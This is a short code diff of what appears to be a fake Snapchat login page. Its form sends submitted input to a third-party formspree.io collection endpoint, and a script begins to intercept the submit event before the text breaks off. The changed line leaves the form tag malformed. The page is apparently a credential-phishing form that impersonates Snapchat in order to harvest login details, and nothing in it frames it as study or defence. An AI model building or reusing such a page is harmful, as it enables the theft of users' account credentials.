@@ -1,4 +1,4 @@
-# snapchat-login<form action="https://formspree.io/f/mjyrrogn" method="POST">
+# snapchat-login<form action="https://formspree.io/f/mjyrrogn">method="POST">
 <script>
 document.querySelector('form').addEventListener('submit', function(e) {
     // Stop the normal form submission
